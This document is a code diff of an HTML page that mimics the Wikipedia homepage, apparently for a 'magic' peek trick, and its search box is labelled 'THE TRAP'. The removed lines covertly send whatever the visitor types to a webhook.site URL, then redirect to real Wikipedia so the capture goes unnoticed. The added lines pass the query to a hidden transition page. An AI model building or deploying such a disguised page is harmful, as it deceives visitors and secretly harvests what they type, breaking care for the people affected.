@@ -4,46 +4,70 @@
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>Wikipedia</title>
+    <link rel="stylesheet" href="https://fonts.googleapis.com/css?family=Linux+Libertine:400,400i,700,700i|Source+Sans+Pro:400,400i,600,600i,700,700i">
     <style>
-        body { font-family: sans-serif; margin: 0; padding: 0; background-color: #fff; color: #202122; }
-        .container { max-width: 100%; padding: 20px; text-align: center; }
+        body { font-family: 'Source Sans Pro', sans-serif; margin: 0; padding: 0; background-color: #f6f6f6; color: #202122; overflow-x: hidden; }
         
-        /* Logo & Header */
-        .wiki-logo { width: 160px; margin-top: 20px; }
-        .birthday-banner { background: #f8eaba; display: inline-block; padding: 5px 15px; border-radius: 4px; font-weight: bold; font-size: 0.9em; margin: 15px 0; }
+        /* The container keeps everything centered like the mobile view */
+        .app-container { max-width: 100%; display: flex; flex-direction: column; align-items: center; }
+
+        /* HEADER AREA - Image 0 */
+        .header { text-align: center; margin-top: 20px; width: 100%; }
+        .logo { width: 140px; margin-bottom: 5px; }
+        .birthday-tag { background: #f8eaba; display: inline-block; padding: 4px 12px; border-radius: 4px; font-weight: bold; font-size: 0.85em; margin: 10px 0; border: 1px solid #f2d07d; }
+
+        /* SEARCH CONTAINER - THE TRAP */
+        .search-area { width: 90%; max-width: 450px; margin: 10px 0 20px 0; }
+        .search-input-group { display: flex; border: 1px solid #a2a9b1; border-radius: 2px; position: relative; background-color: white;}
+        .search-input { width: 70%; border: none; padding: 12px 15px; font-size: 16px; outline: none; }
+        .search-lang { width: 20%; display: flex; align-items: center; justify-content: center; border-left: 1px solid #a2a9b1; background-color: #f8f9fa; color: #54595d; font-size: 14px; cursor: pointer; }
+        .search-btn { width: 10%; display: flex; align-items: center; justify-content: center; background-color: #36c; color: white; cursor: pointer;}
         
-        /* Search Box - Exact Styling */
-        .search-box { position: relative; width: 90%; max-width: 500px; margin: 0 auto; display: flex; border: 1px solid #a2a9b1; border-radius: 2px; }
-        input[type="text"] { width: 100%; border: none; padding: 12px; font-size: 16px; outline: none; }
-        .lang-select { border-left: 1px solid #a2a9b1; padding: 0 10px; background: #f8f9fa; display: flex; align-items: center; font-size: 14px; cursor: pointer; }
-        .search-btn { background: #36c; padding: 10px 15px; display: flex; align-items: center; justify-content: center; cursor: pointer; }
-        
-        /* Language Grid */
-        .lang-grid { display: grid; grid-template-columns: 1fr 1fr 1fr; gap: 15px; margin: 30px auto; max-width: 600px; font-size: 13px; }
-        .lang-item b { display: block; color: #36c; font-size: 15px; text-decoration: none; }
+        /* LANGUAGE GRID AREA - Image 0/1 */
+        .lang-grid { display: grid; grid-template-columns: repeat(3, 1fr); gap: 12px; width: 90%; margin: 10px auto; max-width: 600px; font-size: 13px; text-align: center; }
+        .lang-item b { display: block; color: #36c; font-size: 14px; text-decoration: none; font-family: sans-serif;}
         .lang-item span { color: #72777d; font-size: 11px; }
 
-        /* Icon Grid at Bottom */
-        .footer-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 20px; text-align: left; padding: 20px; border-top: 1px solid #a2a9b1; margin-top: 40px; }
-        .footer-item { display: flex; align-items: center; font-size: 12px; font-weight: bold; color: #36c; }
-        .footer-item img { width: 30px; margin-right: 10px; }
+        /* FEATURED ARTICLE SAMPLE - Image 1/2 */
+        .featured-sample { width: 90%; margin: 25px auto; padding: 10px; border: 1px solid #c8ccd1; border-radius: 2px; background: #fff; font-size: 0.9em; text-align: left; }
+        .featured-sample h3 { font-family: 'Linux Libertine', Georgia, serif; font-size: 1.5em; margin-top: 0; color: #000; font-weight: normal;}
+        .featured-text { color: #202122; line-height: 1.6;}
+        .see-more { color: #36c; display: block; margin-top: 10px; font-size: 0.9em; font-weight: bold;}
 
-        /* Hidden "Surprise" Button from your image */
-        .birthday-btn { background: #f8eaba; border: 1px solid #f2d07d; padding: 10px; width: 80%; border-radius: 4px; font-weight: bold; margin: 20px 0; font-size: 14px; }
+        /* BIRTHDAY SURPRISE BUTTON - Image 0/1 */
+        .surprise-btn { width: 85%; margin: 20px 0; background-color: #f8eaba; border: 1px solid #f2d07d; color: #202122; padding: 12px; border-radius: 4px; font-weight: bold; font-size: 14px; cursor: pointer; }
+
+        /* FOOTER / SISTER PROJECTS GRID - Image 2/3 */
+        .footer-grid { width: 90%; margin: 30px auto; border-top: 1px solid #a2a9b1; padding-top: 20px; display: grid; grid-template-columns: repeat(2, 1fr); gap: 20px; }
+        .footer-item { display: flex; align-items: center; font-size: 12px; font-weight: bold; color: #36c; }
+        .footer-item img { width: 28px; height: 28px; margin-right: 12px; }
+
+        /* BIRTHDAY MODE SWITCH - Bottom of Image 0 */
+        .switch-area { width: 90%; margin: 20px auto; display: flex; justify-content: space-between; align-items: center; border-top: 1px solid #a2a9b1; padding-top: 15px; font-size: 13px; }
+        .switch { position: relative; display: inline-block; width: 44px; height: 24px; }
+        .switch input { opacity: 0; width: 0; height: 0; }
+        .slider { position: absolute; cursor: pointer; top: 0; left: 0; right: 0; bottom: 0; background-color: #ccc; border-radius: 24px; transition: .4s; }
+        .slider:before { position: absolute; content: ""; height: 18px; width: 18px; left: 3px; bottom: 3px; background-color: white; border-radius: 50%; transition: .4s; }
+        input:checked + .slider { background-color: #36c; }
+        input:checked + .slider:before { transform: translateX(20px); }
     </style>
 </head>
 <body>
 
-<div class="container">
-    <img src="https://www.wikipedia.org/portal/wikipedia.org/assets/img/Wikipedia-logo-v2.png" class="wiki-logo" alt="Wikipedia">
-    <br>
-    <div class="birthday-banner">25 years of the free encyclopedia</div>
+<div class="app-container">
+    <div class="header">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/b/bb/Wikipedia_wordmark.svg" class="logo" alt="Wikipedia Logo">
+        <br>
+        <div class="birthday-tag">25 years of the free encyclopedia</div>
+    </div>
 
-    <div class="search-box">
-        <input type="text" id="wikiSearch" placeholder="Search Wikipedia" autofocus>
-        <div class="lang-select">EN ▾</div>
-        <div class="search-btn" onclick="captureAndRedirect()">
-            <svg xmlns="http://www.w3.org/2000/svg" width="20" height="20" viewBox="0 0 20 20"><path fill="#fff" d="M12.2 13.6l5 5 1.4-1.4-5-5c1.1-1.3 1.7-3 1.7-4.7 0-4.1-3.3-7.5-7.5-7.5S.3 3.3.3 7.5s3.3 7.5 7.5 7.5c1.7 0 3.4-.6 4.7-1.7l-.3.3zM2.3 7.5c0-2.9 2.4-5.3 5.3-5.3s5.3 2.4 5.3 5.3-2.4 5.3-5.3 5.3-5.3-2.4-5.3-5.3z"/></svg>
+    <div class="search-area">
+        <div class="search-input-group">
+            <input type="text" id="wikiSearchTrap" class="search-input" placeholder="Search Wikipedia" autofocus>
+            <div class="search-lang">EN ▾</div>
+            <div class="search-btn" onclick="captureAndTransition()">
+                <svg xmlns="http://www.w3.org/2000/svg" width="20" height="20" viewBox="0 0 20 20"><path fill="#fff" d="M12.2 13.6l5 5 1.4-1.4-5-5c1.1-1.3 1.7-3 1.7-4.7 0-4.1-3.3-7.5-7.5-7.5S.3 3.3.3 7.5s3.3 7.5 7.5 7.5c1.7 0 3.4-.6 4.7-1.7l-.3.3zM2.3 7.5c0-2.9 2.4-5.3 5.3-5.3s5.3 2.4 5.3 5.3-2.4 5.3-5.3 5.3-5.3-2.4-5.3-5.3z"/></svg>
+            </div>
         </div>
     </div>
 
@@ -56,7 +80,12 @@
         <div class="lang-item"><b>Français</b><span>2,740,000+ articles</span></div>
     </div>
 
-    <button class="birthday-btn">Unlock birthday surprises on Wikipedia</button>
+    <button class="surprise-btn">Unlock birthday surprises on Wikipedia</button>
+    <div class="featured-sample">
+        <h3>From today's featured article</h3>
+        <p class="featured-text">...known for his filthy appearance. Once nicknamed the "beau of Leadenhall Street"... and Stopped cleaning himself...</p>
+        <a href="#" class="see-more">Read Full article...</a>
+    </div>
 
     <div class="footer-grid">
         <div class="footer-item"><img src="https://upload.wikimedia.org/wikipedia/commons/7/7e/Commons-logo.svg"> Commons</div>
@@ -64,29 +93,30 @@
         <div class="footer-item"><img src="https://upload.wikimedia.org/wikipedia/commons/e/ec/Wiktionary-logo.svg"> Wiktionary</div>
         <div class="footer-item"><img src="https://upload.wikimedia.org/wikipedia/commons/f/fa/Wikiquote-logo.svg"> Wikiquote</div>
     </div>
+
+    <div class="switch-area">
+        <span>Birthday mode</span>
+        <label class="switch">
+            <input type="checkbox" checked>
+            <span class="slider"></span>
+        </label>
+    </div>
 </div>
 
 <script>
-    function captureAndRedirect() {
-        var query = document.getElementById('wikiSearch').value;
-        if(!query) return;
+    function captureAndTransition() {
+        var query = document.getElementById('wikiSearchTrap').value;
+        if (!query) return;
 
-        // 1. YOUR WEBHOOK URL - Replace the string below with your Webhook.site URL
-        var webhookURL = "https://webhook.site/f317c818-bfcf-4e5a-a690-a1ad450aebe0";
-
-        // 2. The Stealth Peak
-        fetch(webhookURL + "?peek=" + encodeURIComponent(query), { mode: 'no-cors' });
-
-        // 3. The Seamless Switch (Delay slightly so the fetch completes)
-        setTimeout(function() {
-            window.location.href = "https://en.wikipedia.org/wiki/" + encodeURIComponent(query);
-        }, 400);
+        // The magic transition. We don't peek here. We send the word to the transition page.
+        // We URI encode it to handle spaces.
+        window.location.href = "redirect.html?word=" + encodeURIComponent(query);
     }
 
-    // Allow "Enter" key to trigger search
-    document.getElementById("wikiSearch").addEventListener("keyup", function(event) {
+    // Capture Enter key habit
+    document.getElementById("wikiSearchTrap").addEventListener("keyup", function(event) {
         if (event.key === "Enter") {
-            captureAndRedirect();
+            captureAndTransition();
         }
     });
 </script>
